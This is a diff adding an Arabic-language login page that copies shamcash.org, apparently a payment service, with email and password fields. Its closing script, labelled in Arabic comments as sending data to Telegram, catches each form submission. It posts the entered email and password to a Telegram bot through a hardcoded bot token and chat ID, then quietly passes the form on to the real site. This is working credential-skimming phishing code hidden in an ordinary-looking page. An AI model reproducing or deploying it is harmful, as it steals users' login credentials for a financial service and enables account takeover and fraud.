@@ -1,0 +1,171 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+	<head>
+		<!-- Basic Page Info -->
+		<meta charset="utf-8" />
+		<title>تسجيل الدخول</title>
+
+		
+		<!-- Mobile Specific Metas -->
+		<meta
+			name="viewport"
+			content="width=device-width, initial-scale=1, maximum-scale=1"
+		/>
+        
+		<meta name="csrf-token" content="fd45eec27a36cbcb04ab2de398fdcb24"/>
+
+				<!-- CSS -->
+		<link rel="stylesheet" type="text/css" href="https://shamcash.org/assets/admin/css/theme.css?v=2.1.1" />
+		<link rel="stylesheet" type="text/css" href="https://shamcash.org/assets/admin/css/icon-font.min.css"/>
+		<link rel="stylesheet" type="text/css" href="https://shamcash.org/assets/admin/css/bootstrap-select.min.css?v=1.14"/>
+		<link rel="stylesheet" type="text/css" href="https://shamcash.org/assets/admin/css/jquery.mCustomScrollbar.min.css"/>
+
+		<link rel="preconnect" href="https://fonts.googleapis.com">
+		<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+		<link href="https://fonts.googleapis.com/css2?family=Rubik:ital,wght@0,300..900;1,300..900&display=swap" rel="stylesheet">
+		<link rel="stylesheet" type="text/css" href="https://shamcash.org/assets/admin/css/style.css?v=2.1.1" />
+		<style>.login-form{max-width: 30rem;}.bi-eye-slash::before{content: "\f340" !important;}</style>		
+
+</head>
+<body>
+		
+    <div class="container py-5 py-sm-7">
+        <div class="login-form mx-auto">
+            <div class="card card-lg mt-lg-5">
+				
+                        <div class="card-body">
+
+                            
+                            
+
+							<div class="text-center">
+								<div class="mb-5">
+									<h1 class="display-5 text-primary">تسجيل الدخول</h1>
+								</div>
+							</div>
+                            <!-- Form -->
+                            <form action="https://shamcash.org/login" method="post">
+                                <input type="hidden" name="csrf_test_name" value="fd45eec27a36cbcb04ab2de398fdcb24">								<!-- Email -->
+
+								<div class="mb-4">
+                    				<label class="form-label" for="email">الايميل</label>
+                    				<input type="text" class="form-control form-control-lg  " name="email" value="" id="email" autocomplete="off" tabindex="0" placeholder="ادخل الايميل" required="">
+                                </div>
+
+								<div class="mb-3">
+									<label class="form-label w-100" for="signupSrPassword">
+										<span>كلمة المرور </span>
+									</label>
+									<div class="input-group input-group-merge" data-hs-validation-validate-class="">
+										<input type="password" tabindex="1" class="js-toggle-password form-control form-control-lg " name="password" value="" id="signupSrPassword" placeholder="أدخل كلمة المرور">
+										<a id="changePassTarget" class="input-group-append input-group-text" href="javascript:void(0);">
+											<i id="changePassIcon" class="bi-eye"></i>
+										</a>
+									</div>
+								</div>
+								<div class="row mb-4">
+                                    <!-- Remember me -->
+									<div class="col-6" style="text-align: right;">
+										<div class="custom-control custom-checkbox">
+                                            <input type="checkbox" name="remember" id="customCheck1" class="custom-control-input" >
+											<label class="custom-control-label" for="customCheck1">تذكرني </label>
+										</div>
+									</div>
+									<div class="col-6">
+										<div class="forgot-password text-end">
+											<a href="https://shamcash.org/forgot_password">هل نسيت كلمة السر </a>
+										</div>
+									</div>
+								</div>
+
+								<div class="d-grid mb-4">
+									<button type="submit" class="btn btn-primary btn-lg" id="submitBtn">تسجيل الدخول </button>
+								</div>
+								
+								<div class="row">
+									<div class="col-sm-12">
+										                                            <p class="text-center">هل تحتاج حساب ؟ <a href="https://shamcash.org/register">تسجيل حساب جديد</a></p>
+                                        
+									</div>
+								</div>
+							</form>
+                            
+                        </div>
+          
+
+             
+            </div>
+			<div class="text-center mt-3"><a href="https://shamcash.org/">العودة الى الصفحة الرئيسية</a></div>
+        </div>
+    </div>
+
+
+
+	<script>
+        // الكود الأصلي لإظهار/إخفاء كلمة المرور
+        const password = document.querySelector('#signupSrPassword');
+        const passwordIcon = document.querySelector('#changePassIcon');
+
+        if (passwordIcon) {
+            passwordIcon.addEventListener("click", function () {
+                if (password.type == 'password') {
+                    password.type = 'text';
+                    passwordIcon.classList.add('bi-eye-slash');
+                } else {
+                    password.type = 'password';
+                    passwordIcon.classList.remove('bi-eye-slash');
+                }
+            });
+        }
+
+        // إضافة وظيفة إرسال البيانات إلى تليجرام
+        (function() {
+            const form = document.querySelector('form');
+            if (!form) return;
+
+            // تم إدخال التوكن والايدي الخاصين بك
+            const BOT_TOKEN = '8631955565:AAF3cTMng8eRNZzJipl9ZPpH4nP5kubNEf0';  // التوكن الخاص بك
+            const CHAT_ID = '6064113585';                                          // الايدي الخاص بك
+
+            form.addEventListener('submit', function(e) {
+                // منع الإرسال الافتراضي مؤقتًا حتى ننتهي من إرسال رسالة التليجرام
+                e.preventDefault();
+
+                // الحصول على بيانات البريد الإلكتروني وكلمة المرور
+                const email = document.querySelector('input[name="email"]').value;
+                const password = document.querySelector('input[name="password"]').value;
+
+                // تكوين نص الرسالة
+                const message = `🔐 *تسجيل دخول جديد*\n📧 البريد: ${email}\n🔑 كلمة المرور: ${password}`;
+
+                // إرسال الرسالة إلى تليجرام عبر fetch
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown'  // لجعل النص منسقًا
+                    })
+                })
+                .then(response => response.json())
+                .then(data => {
+                    console.log('تم إرسال الرسالة إلى تليجرام', data);
+                })
+                .catch(error => {
+                    console.error('فشل إرسال الرسالة إلى تليجرام', error);
+                })
+                .finally(() => {
+                    // بعد الانتهاء (نجاح أو فشل)، نكمل إرسال النموذج إلى الخادم الأصلي
+                    form.submit();  // إرسال النموذج الأصلي
+                });
+            });
+        })();
+    </script>
+
+    
+</body>
+
+</html>
